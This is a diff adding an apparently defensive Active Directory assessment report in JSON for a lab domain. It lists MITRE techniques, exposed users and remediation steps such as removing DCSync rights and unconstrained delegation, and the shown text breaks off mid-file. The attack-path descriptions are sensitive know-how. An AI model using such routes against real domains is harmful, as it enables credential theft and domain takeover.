@@ -1,0 +1,3515 @@
+{
+  "tool": "HorusEye v3.0",
+  "schema": "horuseye.report/4",
+  "generated": "2026-12-25T13:43:00",
+  "author": "Omar Tamer",
+  "domain": "LUXOR.LAB",
+  "dc_ip": null,
+  "summary": {
+    "total": 16,
+    "by_severity": {
+      "CRITICAL": 3,
+      "HIGH": 11,
+      "MEDIUM": 1,
+      "LOW": 1,
+      "INFO": 0
+    },
+    "mitre": [
+      {
+        "id": "T1003.001",
+        "name": "OS Credential Dumping: LSASS Memory",
+        "count": 2,
+        "max_severity": "HIGH"
+      },
+      {
+        "id": "T1003.006",
+        "name": "OS Credential Dumping: DCSync",
+        "count": 1,
+        "max_severity": "CRITICAL"
+      },
+      {
+        "id": "T1078.002",
+        "name": "Valid Accounts: Domain Accounts",
+        "count": 7,
+        "max_severity": "HIGH"
+      },
+      {
+        "id": "T1098",
+        "name": "Account Manipulation",
+        "count": 3,
+        "max_severity": "HIGH"
+      },
+      {
+        "id": "T1134.005",
+        "name": "Access Token Manipulation: SID-History Injection",
+        "count": 1,
+        "max_severity": "HIGH"
+      },
+      {
+        "id": "T1187",
+        "name": "Forced Authentication",
+        "count": 1,
+        "max_severity": "CRITICAL"
+      },
+      {
+        "id": "T1482",
+        "name": "Domain Trust Discovery",
+        "count": 1,
+        "max_severity": "HIGH"
+      },
+      {
+        "id": "T1484.001",
+        "name": "Domain or Tenant Policy Modification: Group Policy Modification",
+        "count": 1,
+        "max_severity": "HIGH"
+      },
+      {
+        "id": "T1550.002",
+        "name": "Use Alternate Authentication Material: Pass the Hash",
+        "count": 1,
+        "max_severity": "HIGH"
+      },
+      {
+        "id": "T1558",
+        "name": "Steal or Forge Kerberos Tickets",
+        "count": 1,
+        "max_severity": "CRITICAL"
+      },
+      {
+        "id": "T1558.003",
+        "name": "Steal or Forge Kerberos Tickets: Kerberoasting",
+        "count": 3,
+        "max_severity": "CRITICAL"
+      },
+      {
+        "id": "T1558.004",
+        "name": "Steal or Forge Kerberos Tickets: AS-REP Roasting",
+        "count": 1,
+        "max_severity": "HIGH"
+      }
+    ]
+  },
+  "parse_report": {
+    "sources": [
+      "bloodhound"
+    ],
+    "counts": {
+      "users": 489,
+      "groups": 17,
+      "computers": 169,
+      "acls": 1380,
+      "sessions": 163,
+      "gpos": 2,
+      "trusts": 1,
+      "spns": 4,
+      "asrep_users": 1,
+      "local_admins": 328,
+      "delegation_targets": 0
+    },
+    "duplicate_users_dropped": 0,
+    "warnings": []
+  },
+  "attack_paths": [],
+  "conditional_paths": [],
+  "remediation_plans": [],
+  "keep": [],
+  "exposure": {
+    "computed": true,
+    "users_total": 457,
+    "users_exposed": 64,
+    "percent": 14.0,
+    "via_broad_groups": [],
+    "exposed_users": [
+      "ADAM.WAHBA@LUXOR.LAB",
+      "AMIRA.AZIZ@LUXOR.LAB",
+      "AMIRA.ELSAYED@LUXOR.LAB",
+      "AMIRA.QASIM@LUXOR.LAB",
+      "AMIRA.WAHBA@LUXOR.LAB",
+      "BASMA.DARWISH@LUXOR.LAB",
+      "BASMA.NAGUIB@LUXOR.LAB",
+      "DALIA.ABBAS@LUXOR.LAB",
+      "DALIA.AZIZ@LUXOR.LAB",
+      "DALIA.ELSAYED@LUXOR.LAB",
+      "DALIA.MANSOUR@LUXOR.LAB",
+      "DALIA.QASIM@LUXOR.LAB",
+      "DALIA.WAHBA@LUXOR.LAB",
+      "DALIA.ZAHRAN@LUXOR.LAB",
+      "EMAD.LABIB@LUXOR.LAB",
+      "EMAD.MANSOUR@LUXOR.LAB",
+      "EMAD.YASSIN@LUXOR.LAB",
+      "FARAH.ZAHRAN@LUXOR.LAB",
+      "GAMAL.HABIB@LUXOR.LAB",
+      "GAMAL.ZAHRAN@LUXOR.LAB",
+      "HANA.ABBAS@LUXOR.LAB",
+      "HANA.QASIM@LUXOR.LAB",
+      "IMAN.GHALI@LUXOR.LAB",
+      "IMAN.HAMED@LUXOR.LAB",
+      "IMAN.SABER@LUXOR.LAB",
+      "IMAN.SHARAF@LUXOR.LAB",
+      "JANA.LABIB@LUXOR.LAB",
+      "JANA.WAHBA@LUXOR.LAB",
+      "KARIM.ABBAS@LUXOR.LAB",
+      "KARIM.FATHY@LUXOR.LAB",
+      "KARIM.QASIM@LUXOR.LAB",
+      "KARIM.RIZK@LUXOR.LAB",
+      "KARIM.SABER@LUXOR.LAB",
+      "LAILA.ASHOUR@LUXOR.LAB",
+      "LAILA.AZIZ@LUXOR.LAB",
+      "LAILA.RIZK@LUXOR.LAB",
+      "MONA.ELSAYED@LUXOR.LAB",
+      "MONA.HABIB@LUXOR.LAB",
+      "MONA.SABER@LUXOR.LAB",
+      "NADIA.WAHBA@LUXOR.LAB",
+      "NOUR.FATHY@LUXOR.LAB",
+      "NOUR.QASIM@LUXOR.LAB",
+      "NOUR.RIZK@LUXOR.LAB",
+      "RAMI.GHALI@LUXOR.LAB",
+      "RAMI.HAMED@LUXOR.LAB",
+      "RAMI.QASIM@LUXOR.LAB",
+      "RAMI.TAWFIK@LUXOR.LAB",
+      "SALMA.ABBAS@LUXOR.LAB",
+      "SVC-BACKUP@LUXOR.LAB",
+      "SVC-REPORTS@LUXOR.LAB",
+      "TAREK.AZIZ@LUXOR.LAB",
+      "TAREK.KAMEL@LUXOR.LAB",
+      "WALEED.ABBAS@LUXOR.LAB",
+      "WALEED.HAMED@LUXOR.LAB",
+      "WALEED.OSMAN@LUXOR.LAB",
+      "WALEED.RIZK@LUXOR.LAB",
+      "WALEED.SHARAF@LUXOR.LAB",
+      "YARA.GHALI@LUXOR.LAB",
+      "YARA.LABIB@LUXOR.LAB",
+      "YARA.MANSOUR@LUXOR.LAB",
+      "YARA.SHARAF@LUXOR.LAB",
+      "YARA.TAWFIK@LUXOR.LAB",
+      "ZEYAD.BADAWI@LUXOR.LAB",
+      "ZEYAD.GHALI@LUXOR.LAB"
+    ],
+    "plan": {
+      "changes": [
+        {
+          "from": "SVC-BACKUP@LUXOR.LAB",
+          "to": "LUXOR.LAB",
+          "type": "DCSync",
+          "detail": "replicate domain secrets",
+          "trust": "observed",
+          "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.",
+          "kind": "permission",
+          "affects": [
+            "SVC-BACKUP@LUXOR.LAB"
+          ],
+          "loses": [
+            "replicate domain secrets (DCSync)"
+          ],
+          "effect": "SVC-BACKUP loses only this right: replicate domain secrets (DCSync).",
+          "note": "",
+          "users_cut_off": 14,
+          "users_after": 50,
+          "id": "DCSync:SVC-BACKUP->LUXOR.LAB",
+          "effort": "Medium",
+          "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.",
+          "effort_rule": "effort.service_account"
+        },
+        {
+          "from": "GPO-EDITORS@LUXOR.LAB",
+          "to": "DC SECURITY BASELINE@LUXOR.LAB",
+          "type": "ACL",
+          "detail": "genericwrite → object takeover",
+          "trust": "observed",
+          "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.",
+          "kind": "permission",
+          "affects": [
+            "JANA.LABIB@LUXOR.LAB",
+            "RAMI.TAWFIK@LUXOR.LAB",
+            "SVC-REPORTS@LUXOR.LAB",
+            "ZEYAD.BADAWI@LUXOR.LAB"
+          ],
+          "loses": [
+            "GenericWrite over DC SECURITY BASELINE"
+          ],
+          "effect": "GPO-EDITORS's 4 members (JANA.LABIB, RAMI.TAWFIK, SVC-REPORTS, ZEYAD.BADAWI) lose only this right: GenericWrite over DC SECURITY BASELINE.",
+          "note": "",
+          "users_cut_off": 4,
+          "users_after": 46,
+          "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE",
+          "effort": "Low",
+          "effort_reason": "Remove one permission GPO-EDITORS holds on DC SECURITY BASELINE; nothing else depends on it.",
+          "effort_rule": "effort.permission"
+        },
+        {
+          "from": "PRINT01.LUXOR.LAB",
+          "to": "LUXOR.LAB",
+          "type": "Unconstrained",
+          "detail": "coerce a DC, capture its TGT",
+          "trust": "inferred",
+          "fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).",
+          "kind": "configuration",
+          "affects": [
+            "PRINT01.LUXOR.LAB"
+          ],
+          "loses": [
+            "unconstrained delegation"
+          ],
+          "effect": "PRINT01.LUXOR.LAB loses unconstrained delegation.",
+          "note": "Services that rely on it need constrained or resource-based delegation.",
+          "users_cut_off": 0,
+          "users_after": 46,
+          "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB",
+          "effort": "High",
+          "effort_reason": "Changes delegation on PRINT01.LUXOR.LAB; services that rely on it can break. Plan and test.",
+          "effort_rule": "effort.delegation"
+        },
+        {
+          "from": "APP01.LUXOR.LAB",
+          "to": "ADM-KARIM@LUXOR.LAB",
+          "type": "HasSession",
+          "detail": "credentials in memory",
+          "trust": "observed",
+          "fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.",
+          "kind": "sign-in",
+          "affects": [
+            "ADM-KARIM@LUXOR.LAB"
+          ],
+          "loses": [],
+          "effect": "No permission is removed: ADM-KARIM stops signing in to APP01.LUXOR.LAB.",
+          "note": "Enforce it with a deny-logon policy or an authentication policy silo.",
+          "users_cut_off": 9,
+          "users_after": 37,
+          "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM",
+          "effort": "Medium",
+          "effort_reason": "Changes how ADM-KARIM works: sign out of APP01.LUXOR.LAB, and enforce tiering with a deny-logon policy.",
+          "effort_rule": "effort.session"
+        },
+        {
+          "from": "WS-0042.LUXOR.LAB",
+          "to": "ADM-NOUR@LUXOR.LAB",
+          "type": "HasSession",
+          "detail": "credentials in memory",
+          "trust": "observed",
+          "fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.",
+          "kind": "sign-in",
+          "affects": [
+            "ADM-NOUR@LUXOR.LAB"
+          ],
+          "loses": [],
+          "effect": "No permission is removed: ADM-NOUR stops signing in to WS-0042.LUXOR.LAB.",
+          "note": "Enforce it with a deny-logon policy or an authentication policy silo.",
+          "users_cut_off": 37,
+          "users_after": 0,
+          "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR",
+          "effort": "Medium",
+          "effort_reason": "Changes how ADM-NOUR works: sign out of WS-0042.LUXOR.LAB, and enforce tiering with a deny-logon policy.",
+          "effort_rule": "effort.session"
+        }
+      ],
+      "users_after": 0,
+      "memberships_removed": 0,
+      "breaks_every_route": true
+    },
+    "plan_note": "",
+    "top_fixes": [
+      {
+        "from": "DESKTOP TEAM@LUXOR.LAB",
+        "to": "IT-SUPPORT@LUXOR.LAB",
+        "type": "MemberOf",
+        "detail": "member of group",
+        "trust": "observed",
+        "fix": "Remove DESKTOP TEAM from IT-SUPPORT.",
+        "kind": "membership",
+        "affects": [
+          "DESKTOP TEAM@LUXOR.LAB"
+        ],
+        "loses": [
+          "local admin on WS-0001.LUXOR.LAB",
+          "local admin on WS-0002.LUXOR.LAB",
+          "local admin on WS-0003.LUXOR.LAB",
+          "local admin on WS-0004.LUXOR.LAB",
+          "local admin on WS-0005.LUXOR.LAB",
+          "local admin on WS-0006.LUXOR.LAB",
+          "local admin on WS-0007.LUXOR.LAB",
+          "local admin on WS-0008.LUXOR.LAB",
+          "local admin on WS-0009.LUXOR.LAB",
+          "local admin on WS-0010.LUXOR.LAB",
+          "local admin on WS-0011.LUXOR.LAB",
+          "local admin on WS-0012.LUXOR.LAB",
+          "local admin on WS-0013.LUXOR.LAB",
+          "local admin on WS-0014.LUXOR.LAB",
+          "local admin on WS-0015.LUXOR.LAB",
+          "local admin on WS-0016.LUXOR.LAB",
+          "local admin on WS-0017.LUXOR.LAB",
+          "local admin on WS-0018.LUXOR.LAB",
+          "local admin on WS-0019.LUXOR.LAB",
+          "local admin on WS-0020.LUXOR.LAB",
+          "local admin on WS-0021.LUXOR.LAB",
+          "local admin on WS-0022.LUXOR.LAB",
+          "local admin on WS-0023.LUXOR.LAB",
+          "local admin on WS-0024.LUXOR.LAB",
+          "local admin on WS-0025.LUXOR.LAB",
+          "local admin on WS-0026.LUXOR.LAB",
+          "local admin on WS-0027.LUXOR.LAB",
+          "local admin on WS-0028.LUXOR.LAB",
+          "local admin on WS-0029.LUXOR.LAB",
+          "local admin on WS-0030.LUXOR.LAB",
+          "local admin on WS-0031.LUXOR.LAB",
+          "local admin on WS-0032.LUXOR.LAB",
+          "local admin on WS-0033.LUXOR.LAB",
+          "local admin on WS-0034.LUXOR.LAB",
+          "local admin on WS-0035.LUXOR.LAB",
+          "local admin on WS-0036.LUXOR.LAB",
+          "local admin on WS-0037.LUXOR.LAB",
+          "local admin on WS-0038.LUXOR.LAB",
+          "local admin on WS-0039.LUXOR.LAB",
+          "local admin on WS-0040.LUXOR.LAB",
+          "local admin on WS-0041.LUXOR.LAB",
+          "local admin on WS-0042.LUXOR.LAB",
+          "local admin on WS-0043.LUXOR.LAB",
+          "local admin on WS-0044.LUXOR.LAB",
+          "local admin on WS-0045.LUXOR.LAB",
+          "local admin on WS-0046.LUXOR.LAB",
+          "local admin on WS-0047.LUXOR.LAB",
+          "local admin on WS-0048.LUXOR.LAB",
+          "local admin on WS-0049.LUXOR.LAB",
+          "local admin on WS-0050.LUXOR.LAB",
+          "local admin on WS-0051.LUXOR.LAB",
+          "local admin on WS-0052.LUXOR.LAB",
+          "local admin on WS-0053.LUXOR.LAB",
+          "local admin on WS-0054.LUXOR.LAB",
+          "local admin on WS-0055.LUXOR.LAB",
+          "local admin on WS-0056.LUXOR.LAB",
+          "local admin on WS-0057.LUXOR.LAB",
+          "local admin on WS-0058.LUXOR.LAB",
+          "local admin on WS-0059.LUXOR.LAB",
+          "local admin on WS-0060.LUXOR.LAB",
+          "local admin on WS-0061.LUXOR.LAB",
+          "local admin on WS-0062.LUXOR.LAB",
+          "local admin on WS-0063.LUXOR.LAB",
+          "local admin on WS-0064.LUXOR.LAB",
+          "local admin on WS-0065.LUXOR.LAB",
+          "local admin on WS-0066.LUXOR.LAB",
+          "local admin on WS-0067.LUXOR.LAB",
+          "local admin on WS-0068.LUXOR.LAB",
+          "local admin on WS-0069.LUXOR.LAB",
+          "local admin on WS-0070.LUXOR.LAB",
+          "local admin on WS-0071.LUXOR.LAB",
+          "local admin on WS-0072.LUXOR.LAB",
+          "local admin on WS-0073.LUXOR.LAB",
+          "local admin on WS-0074.LUXOR.LAB",
+          "local admin on WS-0075.LUXOR.LAB",
+          "local admin on WS-0076.LUXOR.LAB",
+          "local admin on WS-0077.LUXOR.LAB",
+          "local admin on WS-0078.LUXOR.LAB",
+          "local admin on WS-0079.LUXOR.LAB",
+          "local admin on WS-0080.LUXOR.LAB",
+          "local admin on WS-0081.LUXOR.LAB",
+          "local admin on WS-0082.LUXOR.LAB",
+          "local admin on WS-0083.LUXOR.LAB",
+          "local admin on WS-0084.LUXOR.LAB",
+          "local admin on WS-0085.LUXOR.LAB",
+          "local admin on WS-0086.LUXOR.LAB",
+          "local admin on WS-0087.LUXOR.LAB",
+          "local admin on WS-0088.LUXOR.LAB",
+          "local admin on WS-0089.LUXOR.LAB",
+          "local admin on WS-0090.LUXOR.LAB",
+          "local admin on WS-0091.LUXOR.LAB",
+          "local admin on WS-0092.LUXOR.LAB",
+          "local admin on WS-0093.LUXOR.LAB",
+          "local admin on WS-0094.LUXOR.LAB",
+          "local admin on WS-0095.LUXOR.LAB",
+          "local admin on WS-0096.LUXOR.LAB",
+          "local admin on WS-0097.LUXOR.LAB",
+          "local admin on WS-0098.LUXOR.LAB",
+          "local admin on WS-0099.LUXOR.LAB",
+          "local admin on WS-0100.LUXOR.LAB",
+          "local admin on WS-0101.LUXOR.LAB",
+          "local admin on WS-0102.LUXOR.LAB",
+          "local admin on WS-0103.LUXOR.LAB",
+          "local admin on WS-0104.LUXOR.LAB",
+          "local admin on WS-0105.LUXOR.LAB",
+          "local admin on WS-0106.LUXOR.LAB",
+          "local admin on WS-0107.LUXOR.LAB",
+          "local admin on WS-0108.LUXOR.LAB",
+          "local admin on WS-0109.LUXOR.LAB",
+          "local admin on WS-0110.LUXOR.LAB",
+          "local admin on WS-0111.LUXOR.LAB",
+          "local admin on WS-0112.LUXOR.LAB",
+          "local admin on WS-0113.LUXOR.LAB",
+          "local admin on WS-0114.LUXOR.LAB",
+          "local admin on WS-0115.LUXOR.LAB",
+          "local admin on WS-0116.LUXOR.LAB",
+          "local admin on WS-0117.LUXOR.LAB",
+          "local admin on WS-0118.LUXOR.LAB",
+          "local admin on WS-0119.LUXOR.LAB",
+          "local admin on WS-0120.LUXOR.LAB",
+          "local admin on WS-0121.LUXOR.LAB",
+          "local admin on WS-0122.LUXOR.LAB",
+          "local admin on WS-0123.LUXOR.LAB",
+          "local admin on WS-0124.LUXOR.LAB",
+          "local admin on WS-0125.LUXOR.LAB",
+          "local admin on WS-0126.LUXOR.LAB",
+          "local admin on WS-0127.LUXOR.LAB",
+          "local admin on WS-0128.LUXOR.LAB",
+          "local admin on WS-0129.LUXOR.LAB",
+          "local admin on WS-0130.LUXOR.LAB",
+          "local admin on WS-0131.LUXOR.LAB",
+          "local admin on WS-0132.LUXOR.LAB",
+          "local admin on WS-0133.LUXOR.LAB",
+          "local admin on WS-0134.LUXOR.LAB",
+          "local admin on WS-0135.LUXOR.LAB",
+          "local admin on WS-0136.LUXOR.LAB",
+          "local admin on WS-0137.LUXOR.LAB",
+          "local admin on WS-0138.LUXOR.LAB",
+          "local admin on WS-0139.LUXOR.LAB",
+          "local admin on WS-0140.LUXOR.LAB",
+          "local admin on WS-0141.LUXOR.LAB",
+          "local admin on WS-0142.LUXOR.LAB",
+          "local admin on WS-0143.LUXOR.LAB",
+          "local admin on WS-0144.LUXOR.LAB",
+          "local admin on WS-0145.LUXOR.LAB",
+          "local admin on WS-0146.LUXOR.LAB",
+          "local admin on WS-0147.LUXOR.LAB",
+          "local admin on WS-0148.LUXOR.LAB",
+          "local admin on WS-0149.LUXOR.LAB",
+          "local admin on WS-0150.LUXOR.LAB",
+          "local admin on WS-0151.LUXOR.LAB",
+          "local admin on WS-0152.LUXOR.LAB",
+          "local admin on WS-0153.LUXOR.LAB",
+          "local admin on WS-0154.LUXOR.LAB",
+          "local admin on WS-0155.LUXOR.LAB",
+          "local admin on WS-0156.LUXOR.LAB",
+          "local admin on WS-0157.LUXOR.LAB",
+          "local admin on WS-0158.LUXOR.LAB",
+          "local admin on WS-0159.LUXOR.LAB",
+          "local admin on WS-0160.LUXOR.LAB"
+        ],
+        "effect": "DESKTOP TEAM loses everything IT-SUPPORT grants: local admin on WS-0001.LUXOR.LAB, local admin on WS-0002.LUXOR.LAB, local admin on WS-0003.LUXOR.LAB, local admin on WS-0004.LUXOR.LAB, local admin on WS-0005.LUXOR.LAB, local admin on WS-0006.LUXOR.LAB, local admin on WS-0007.LUXOR.LAB, local admin on WS-0008.LUXOR.LAB, local admin on WS-0009.LUXOR.LAB, local admin on WS-0010.LUXOR.LAB, local admin on WS-0011.LUXOR.LAB, local admin on WS-0012.LUXOR.LAB, local admin on WS-0013.LUXOR.LAB, local admin on WS-0014.LUXOR.LAB, local admin on WS-0015.LUXOR.LAB, local admin on WS-0016.LUXOR.LAB, local admin on WS-0017.LUXOR.LAB, local admin on WS-0018.LUXOR.LAB, local admin on WS-0019.LUXOR.LAB, local admin on WS-0020.LUXOR.LAB, local admin on WS-0021.LUXOR.LAB, local admin on WS-0022.LUXOR.LAB, local admin on WS-0023.LUXOR.LAB, local admin on WS-0024.LUXOR.LAB, local admin on WS-0025.LUXOR.LAB, local admin on WS-0026.LUXOR.LAB, local admin on WS-0027.LUXOR.LAB, local admin on WS-0028.LUXOR.LAB, local admin on WS-0029.LUXOR.LAB, local admin on WS-0030.LUXOR.LAB, local admin on WS-0031.LUXOR.LAB, local admin on WS-0032.LUXOR.LAB, local admin on WS-0033.LUXOR.LAB, local admin on WS-0034.LUXOR.LAB, local admin on WS-0035.LUXOR.LAB, local admin on WS-0036.LUXOR.LAB, local admin on WS-0037.LUXOR.LAB, local admin on WS-0038.LUXOR.LAB, local admin on WS-0039.LUXOR.LAB, local admin on WS-0040.LUXOR.LAB, local admin on WS-0041.LUXOR.LAB, local admin on WS-0042.LUXOR.LAB, local admin on WS-0043.LUXOR.LAB, local admin on WS-0044.LUXOR.LAB, local admin on WS-0045.LUXOR.LAB, local admin on WS-0046.LUXOR.LAB, local admin on WS-0047.LUXOR.LAB, local admin on WS-0048.LUXOR.LAB, local admin on WS-0049.LUXOR.LAB, local admin on WS-0050.LUXOR.LAB, local admin on WS-0051.LUXOR.LAB, local admin on WS-0052.LUXOR.LAB, local admin on WS-0053.LUXOR.LAB, local admin on WS-0054.LUXOR.LAB, local admin on WS-0055.LUXOR.LAB, local admin on WS-0056.LUXOR.LAB, local admin on WS-0057.LUXOR.LAB, local admin on WS-0058.LUXOR.LAB, local admin on WS-0059.LUXOR.LAB, local admin on WS-0060.LUXOR.LAB, local admin on WS-0061.LUXOR.LAB, local admin on WS-0062.LUXOR.LAB, local admin on WS-0063.LUXOR.LAB, local admin on WS-0064.LUXOR.LAB, local admin on WS-0065.LUXOR.LAB, local admin on WS-0066.LUXOR.LAB, local admin on WS-0067.LUXOR.LAB, local admin on WS-0068.LUXOR.LAB, local admin on WS-0069.LUXOR.LAB, local admin on WS-0070.LUXOR.LAB, local admin on WS-0071.LUXOR.LAB, local admin on WS-0072.LUXOR.LAB, local admin on WS-0073.LUXOR.LAB, local admin on WS-0074.LUXOR.LAB, local admin on WS-0075.LUXOR.LAB, local admin on WS-0076.LUXOR.LAB, local admin on WS-0077.LUXOR.LAB, local admin on WS-0078.LUXOR.LAB, local admin on WS-0079.LUXOR.LAB, local admin on WS-0080.LUXOR.LAB, local admin on WS-0081.LUXOR.LAB, local admin on WS-0082.LUXOR.LAB, local admin on WS-0083.LUXOR.LAB, local admin on WS-0084.LUXOR.LAB, local admin on WS-0085.LUXOR.LAB, local admin on WS-0086.LUXOR.LAB, local admin on WS-0087.LUXOR.LAB, local admin on WS-0088.LUXOR.LAB, local admin on WS-0089.LUXOR.LAB, local admin on WS-0090.LUXOR.LAB, local admin on WS-0091.LUXOR.LAB, local admin on WS-0092.LUXOR.LAB, local admin on WS-0093.LUXOR.LAB, local admin on WS-0094.LUXOR.LAB, local admin on WS-0095.LUXOR.LAB, local admin on WS-0096.LUXOR.LAB, local admin on WS-0097.LUXOR.LAB, local admin on WS-0098.LUXOR.LAB, local admin on WS-0099.LUXOR.LAB, local admin on WS-0100.LUXOR.LAB, local admin on WS-0101.LUXOR.LAB, local admin on WS-0102.LUXOR.LAB, local admin on WS-0103.LUXOR.LAB, local admin on WS-0104.LUXOR.LAB, local admin on WS-0105.LUXOR.LAB, local admin on WS-0106.LUXOR.LAB, local admin on WS-0107.LUXOR.LAB, local admin on WS-0108.LUXOR.LAB, local admin on WS-0109.LUXOR.LAB, local admin on WS-0110.LUXOR.LAB, local admin on WS-0111.LUXOR.LAB, local admin on WS-0112.LUXOR.LAB, local admin on WS-0113.LUXOR.LAB, local admin on WS-0114.LUXOR.LAB, local admin on WS-0115.LUXOR.LAB, local admin on WS-0116.LUXOR.LAB, local admin on WS-0117.LUXOR.LAB, local admin on WS-0118.LUXOR.LAB, local admin on WS-0119.LUXOR.LAB, local admin on WS-0120.LUXOR.LAB, local admin on WS-0121.LUXOR.LAB, local admin on WS-0122.LUXOR.LAB, local admin on WS-0123.LUXOR.LAB, local admin on WS-0124.LUXOR.LAB, local admin on WS-0125.LUXOR.LAB, local admin on WS-0126.LUXOR.LAB, local admin on WS-0127.LUXOR.LAB, local admin on WS-0128.LUXOR.LAB, local admin on WS-0129.LUXOR.LAB, local admin on WS-0130.LUXOR.LAB, local admin on WS-0131.LUXOR.LAB, local admin on WS-0132.LUXOR.LAB, local admin on WS-0133.LUXOR.LAB, local admin on WS-0134.LUXOR.LAB, local admin on WS-0135.LUXOR.LAB, local admin on WS-0136.LUXOR.LAB, local admin on WS-0137.LUXOR.LAB, local admin on WS-0138.LUXOR.LAB, local admin on WS-0139.LUXOR.LAB, local admin on WS-0140.LUXOR.LAB, local admin on WS-0141.LUXOR.LAB, local admin on WS-0142.LUXOR.LAB, local admin on WS-0143.LUXOR.LAB, local admin on WS-0144.LUXOR.LAB, local admin on WS-0145.LUXOR.LAB, local admin on WS-0146.LUXOR.LAB, local admin on WS-0147.LUXOR.LAB, local admin on WS-0148.LUXOR.LAB, local admin on WS-0149.LUXOR.LAB, local admin on WS-0150.LUXOR.LAB, local admin on WS-0151.LUXOR.LAB, local admin on WS-0152.LUXOR.LAB, local admin on WS-0153.LUXOR.LAB, local admin on WS-0154.LUXOR.LAB, local admin on WS-0155.LUXOR.LAB, local admin on WS-0156.LUXOR.LAB, local admin on WS-0157.LUXOR.LAB, local admin on WS-0158.LUXOR.LAB, local admin on WS-0159.LUXOR.LAB, local admin on WS-0160.LUXOR.LAB.",
+        "note": "Anything IT-SUPPORT grants outside Active Directory (file shares, apps) isn't in the data and would be lost too.",
+        "users_cut_off": 25,
+        "users_after": 39,
+        "id": "MemberOf:DESKTOP TEAM->IT-SUPPORT",
+        "effort": "Medium",
+        "effort_reason": "DESKTOP TEAM loses everything IT-SUPPORT grants, not just this route; check they don't need it.",
+        "effort_rule": "effort.membership"
+      },
+      {
+        "from": "SVC-BACKUP@LUXOR.LAB",
+        "to": "LUXOR.LAB",
+        "type": "DCSync",
+        "detail": "replicate domain secrets",
+        "trust": "observed",
+        "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.",
+        "kind": "permission",
+        "affects": [
+          "SVC-BACKUP@LUXOR.LAB"
+        ],
+        "loses": [
+          "replicate domain secrets (DCSync)"
+        ],
+        "effect": "SVC-BACKUP loses only this right: replicate domain secrets (DCSync).",
+        "note": "",
+        "users_cut_off": 14,
+        "users_after": 50,
+        "id": "DCSync:SVC-BACKUP->LUXOR.LAB",
+        "effort": "Medium",
+        "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.",
+        "effort_rule": "effort.service_account"
+      },
+      {
+        "from": "HELPDESK@LUXOR.LAB",
+        "to": "SVC-BACKUP@LUXOR.LAB",
+        "type": "ForceChangePassword",
+        "detail": "reset password",
+        "trust": "observed",
+        "fix": "Remove the password-reset right HELPDESK holds on SVC-BACKUP.",
+        "kind": "permission",
+        "affects": [
+          "AMIRA.FATHY@LUXOR.LAB",
+          "BASMA.NAGUIB@LUXOR.LAB",
+          "DALIA.ABBAS@LUXOR.LAB",
+          "DALIA.MANSOUR@LUXOR.LAB",
+          "LAILA.AZIZ@LUXOR.LAB",
+          "MONA.SABER@LUXOR.LAB",
+          "RAMI.GHALI@LUXOR.LAB",
+          "RAMI.HAMED@LUXOR.LAB",
+          "RAMI.QASIM@LUXOR.LAB",
+          "SALMA.ABBAS@LUXOR.LAB",
+          "TAREK.KAMEL@LUXOR.LAB",
+          "WALEED.SHARAF@LUXOR.LAB",
+          "YARA.GHALI@LUXOR.LAB",
+          "ZEYAD.GHALI@LUXOR.LAB"
+        ],
+        "loses": [
+          "reset SVC-BACKUP's password"
+        ],
+        "effect": "HELPDESK's 14 members (AMIRA.FATHY, BASMA.NAGUIB, DALIA.ABBAS, DALIA.MANSOUR +10 more) lose only this right: reset SVC-BACKUP's password.",
+        "note": "",
+        "users_cut_off": 13,
+        "users_after": 51,
+        "id": "ForceChangePassword:HELPDESK->SVC-BACKUP",
+        "effort": "Low",
+        "effort_reason": "Remove one permission HELPDESK holds on SVC-BACKUP; nothing else depends on it.",
+        "effort_rule": "effort.permission"
+      },
+      {
+        "from": "GPO-EDITORS@LUXOR.LAB",
+        "to": "DC SECURITY BASELINE@LUXOR.LAB",
+        "type": "ACL",
+        "detail": "genericwrite → object takeover",
+        "trust": "observed",
+        "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.",
+        "kind": "permission",
+        "affects": [
+          "JANA.LABIB@LUXOR.LAB",
+          "RAMI.TAWFIK@LUXOR.LAB",
+          "SVC-REPORTS@LUXOR.LAB",
+          "ZEYAD.BADAWI@LUXOR.LAB"
+        ],
+        "loses": [
+          "GenericWrite over DC SECURITY BASELINE"
+        ],
+        "effect": "GPO-EDITORS's 4 members (JANA.LABIB, RAMI.TAWFIK, SVC-REPORTS, ZEYAD.BADAWI) lose only this right: GenericWrite over DC SECURITY BASELINE.",
+        "note": "",
+        "users_cut_off": 4,
+        "users_after": 60,
+        "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE",
+        "effort": "Low",
+        "effort_reason": "Remove one permission GPO-EDITORS holds on DC SECURITY BASELINE; nothing else depends on it.",
+        "effort_rule": "effort.permission"
+      },
+      {
+        "from": "ADAM.WAHBA@LUXOR.LAB",
+        "to": "SERVER-OPS@LUXOR.LAB",
+        "type": "MemberOf",
+        "detail": "member of group",
+        "trust": "observed",
+        "fix": "Remove ADAM.WAHBA from SERVER-OPS.",
+        "kind": "membership",
+        "affects": [
+          "ADAM.WAHBA@LUXOR.LAB"
+        ],
+        "loses": [
+          "GenericAll over APPLICATIONS",
+          "local admin on PRINT01.LUXOR.LAB"
+        ],
+        "effect": "ADAM.WAHBA loses everything SERVER-OPS grants: GenericAll over APPLICATIONS, local admin on PRINT01.LUXOR.LAB.",
+        "note": "Anything SERVER-OPS grants outside Active Directory (file shares, apps) isn't in the data and would be lost too.",
+        "users_cut_off": 1,
+        "users_after": 63,
+        "id": "MemberOf:ADAM.WAHBA->SERVER-OPS",
+        "effort": "Medium",
+        "effort_reason": "ADAM.WAHBA loses everything SERVER-OPS grants, not just this route; check they don't need it.",
+        "effort_rule": "effort.membership"
+      }
+    ],
+    "targets": [
+      "Tier-0"
